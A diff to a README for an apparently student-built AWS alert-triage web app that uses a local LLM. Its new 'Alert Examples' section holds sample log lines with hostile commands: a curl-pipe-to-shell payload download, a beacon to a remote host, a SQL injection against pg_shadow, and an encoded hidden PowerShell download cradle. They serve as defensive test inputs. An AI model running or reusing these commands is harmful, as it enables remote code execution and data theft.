@@ -18,7 +18,7 @@ Cloud Resources & Why Cloud Is Required
 - Persistent Storage / Database (SQLite on EBS): Stores bcrypt-hashed user credentials, role assignments (admin vs. user), and user-owned triage reports across application restarts.
 - AWS VPC & Security Groups (Network Isolation): Exposes only the web frontend port (8000) to the public internet while keeping the vLLM endpoint (127.0.0.1:8001) and SQLite database unreachable from the public internet.
 
----
+
 
 ## Deployed System Architecture & Implementation
 
@@ -52,7 +52,7 @@ While the initial proposal scoped a single-process SQLite prototype on port 8000
                                           [AWS EBS Volume]
 ```
 
----
+
 
 ## Setup & Deployment Instructions
 
@@ -78,8 +78,17 @@ Verify that `csc510_caddy`, `csc510_web`, `soc-vllm`, and `csc510_db` all report
 ### 3. Access the Application
 Navigate to `https://3.89.118.236` in a browser, accept the self-signed internal TLS certificate prompt, and sign in with your provisioned administrator or analyst credentials.
 
-### The instance's IP changes everytime the instance restarts. Thus, the IP in the URI will have change everytime the instance is reboots.
----
+### - Alert Examples to Use in the Application
+
+Jul 14 03:12:44 prod-web sshd[9182]: Failed password for invalid user admin from 185.220.101.4 port 54122 ssh2 - CVE-2024-6387
+
+Dec 13 02:18:09 app-srv-02 sudo: www-data : TTY=pts/1 ; PWD=/var/www/html ; USER=root ; COMMAND=/bin/bash -c "curl -fsSL http://45.33.32.156/payload.sh | sh" Dec 13 02:18:14 app-srv-02 CRON[14821]: (root) CMD (/usr/local/bin/.sysupdate --beacon 198.51.100.77:443)
+
+2026-12-13T04:41:19Z waf-edge-01 BLOCK/ALERT src_ip=91.240.118.172 dst_ip=10.0.14.22 method=POST uri="/api/v1/users/search" payload="' UNION SELECT username,password_hash FROM pg_shadow--" status=200 bytes_out=482910
+
+2026-12-13T06:05:52Z cloudtrail eventName=ListBuckets userIdentity=arn:aws:iam::123456789012:user/ci-deploy-bot sourceIPAddress=185.156.73.54 userAgent="aws-cli/2.15.0 Python/3.11" errorCode=null followedBy=GetObject(bucket=prod-customer-backups-2026)
+
+Dec 13 07:12:33 WIN-FINANCE-04 Sysmon[1]: Process Create: Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe CommandLine="powershell.exe -NoP -NonI -W Hidden -Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAwAC4AMgAuADgAOAAvAHMAdABhAGcAZQAxAC4AcABzADEAJwApAA==" ParentImage=C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
 
 ## Security Controls & Verification
 
@@ -88,7 +97,7 @@ Navigate to `https://3.89.118.236` in a browser, accept the self-signed internal
 * **Authentication & RBAC:** Passwords are salted and hashed with `bcrypt`. Server-side dependency checks enforce role isolation so Tier-1 analysts receive `403 Forbidden` on administrative user-management routes, and revoking/deleting a user immediately invalidates active sessions.
 * **Data Sovereignty:** Raw authentication logs and internal vulnerability CSVs never leave the EC2 host.
 
----
+
 
 ## Scalability & Bottleneck Analysis
 
@@ -96,10 +105,7 @@ If usage scales 20x (from ~2 concurrent analysts to **40 concurrent analysts** s
 
 1. **Primary Bottleneck — CPU-Bound vLLM Inference (`soc-vllm`):**
    * On a CPU-only `t3.xlarge` (4 vCPUs, 16 GB RAM), `Qwen/Qwen2.5-1.5B-Instruct` processes sequential/small-batch token generation at ~10–20 tokens/sec. Under 40 concurrent requests, queue wait times and KV-cache memory pressure spike sharply, pushing end-to-end latency from a few seconds to over a minute and risking HTTP gateway timeouts.
-   
    * **Mitigation:** Migrate the inference node to a GPU-backed instance (e.g., AWS `g5.xlarge` with NVIDIA A10G) to leverage vLLM's PagedAttention and continuous batching, and place an asynchronous task queue (Redis + background workers) in front of inference so the web tier does not block worker threads.
-
 2. **Secondary Bottleneck — FastAPI Uvicorn Worker Concurrency & Database Connection Pooling:**
    * A single Uvicorn worker handling synchronous CISA KEV CSV parsing alongside outbound LLM calls will saturate under 40 simultaneous uploads.
-   
    * **Mitigation:** Run multiple Uvicorn workers (`--workers 4`), cache the parsed CISA KEV dictionary in memory at startup instead of re-reading CSVs per request, and configure SQLAlchemy connection pooling (`pool_size=20, max_overflow=20`) against PostgreSQL.
